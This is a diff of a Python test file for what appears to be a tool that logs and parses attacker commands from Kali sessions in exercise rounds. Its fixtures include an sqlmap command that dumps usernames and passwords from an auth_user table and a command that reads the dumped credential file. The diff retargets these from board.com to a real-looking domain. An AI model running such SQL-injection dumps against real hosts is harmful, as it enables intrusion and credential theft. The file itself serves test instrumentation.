@@ -44,7 +44,7 @@ def test_commands_shipped_in_the_round_become_command_events_once_at_the_time_th
     held += [*shipped_exec(start - timedelta(minutes=6), 0, 5, 1, "/usr/bin/dash",
                            ["/bin/sh", "/usr/local/libexec/command-mark", "typed", "1"], key="mark"),
              *shipped_exec(start - timedelta(minutes=5), 1, 10, 1, "/usr/bin/ls", ["ls", "before"]),
-             *shipped_exec(start + timedelta(seconds=2), 2, 11, 1, "/usr/bin/curl", ["curl", "http://board.com/"]),
+             *shipped_exec(start + timedelta(seconds=2), 2, 11, 1, "/usr/bin/curl", ["curl", "http://board.fsl.aps.or.kr/"]),
              *shipped_exec(start + timedelta(seconds=4), 3, 12, 1, "/usr/bin/sqlmap", ["sqlmap", "-u", "x"]),
              *beats(start, range(0, 600, 30))]
 
@@ -53,7 +53,7 @@ def test_commands_shipped_in_the_round_become_command_events_once_at_the_time_th
     run = [event["body"] for event in log.after(found.pk, 0, Viewer(staff=True)).events
            if event["kind"] == "command.run"]
     assert (first, again) == (2, 0)
-    assert [(body["command"], body["session"]) for body in run] == [("curl http://board.com/", "4"),
+    assert [(body["command"], body["session"]) for body in run] == [("curl http://board.fsl.aps.or.kr/", "4"),
                                                                     ("sqlmap -u x", "4")]
     assert run[0]["ran_at"] == (start + timedelta(seconds=2)).isoformat()
     assert [command.line for command in service.commands(found)] == [body["command"] for body in run]
@@ -101,7 +101,7 @@ def test_a_session_that_never_marked_its_prompt_is_told_once_from_its_first_comm
 
 ROUND_792 = Path(__file__).parents[2] / "fixtures" / "round-792-kali-audit.jsonl"
 ROUND_792_ROWS = [
-    ("02:49:53.604000", "9", "curl -s -o /dev/null -w 'board %{http_code}\\n' http://board.com/"),
+    ("02:49:53.604000", "9", "curl -s -o /dev/null -w 'board %{http_code}\\n' http://board.fsl.aps.or.kr/"),
     ("02:49:55.224000", "9", "sudo -i"),
     ("02:49:56.780000", "9", "id -u"),
     ("02:50:03.152000", "9", "id -u"),
@@ -149,7 +149,7 @@ def test_round_792_read_split_at_any_record_gives_the_rows_of_one_read_after_the
 
 
 ROUND_936 = Path(__file__).parents[2] / "fixtures" / "round-936-kali-audit.jsonl"
-ROUND_936_PIPELINE = ("sqlmap -u 'http://board.com/?sort=posts_post.id*' --technique=BT --level=5 --risk=3 "
+ROUND_936_PIPELINE = ("sqlmap -u 'http://board.fsl.aps.or.kr/?sort=posts_post.id*' --technique=BT --level=5 --risk=3 "
                       "--dbms=mysql -D board -T auth_user -C username,password --dump --batch --answers=crack=N "
                       "--flush-session | grep --color=auto -vE 'INFO\\] (testing|checking)' | tail -30")
 
@@ -172,7 +172,7 @@ def test_round_936_a_pipeline_read_while_it_still_runs_is_one_line(attacker, mon
 
     rows, _ = round_792_rows(found)
     assert [command for _, _, command in rows] == [ROUND_936_PIPELINE,
-                                                   "clear; cat /home/kali/.local/share/sqlmap/output/board.com/dump/"
+                                                   "clear; cat /home/kali/.local/share/sqlmap/output/board.fsl.aps.or.kr/dump/"
                                                    "board/auth_user.csv"], "review r20: one typed line showed as three"
 
 
@@ -198,9 +198,9 @@ def test_a_send_that_never_answered_parses_as_no_status():
 
 
 def test_the_request_argv_reads_the_body_from_stdin_and_never_from_a_file():
-    argv = tools.request_argv("POST", "http://board.com/x", {"Host": "board.com"}, True, 30)
+    argv = tools.request_argv("POST", "http://board.fsl.aps.or.kr/x", {"Host": "board.fsl.aps.or.kr"}, True, 30)
 
     assert argv[argv.index("--data-binary") + 1] == "@-"
-    assert "--path-as-is" in argv and argv[-1] == "http://board.com/x"
+    assert "--path-as-is" in argv and argv[-1] == "http://board.fsl.aps.or.kr/x"
     with pytest.raises(ValueError):
-        tools.request_argv("TRACE", "http://board.com/", {}, False, 30)
+        tools.request_argv("TRACE", "http://board.fsl.aps.or.kr/", {}, False, 30)
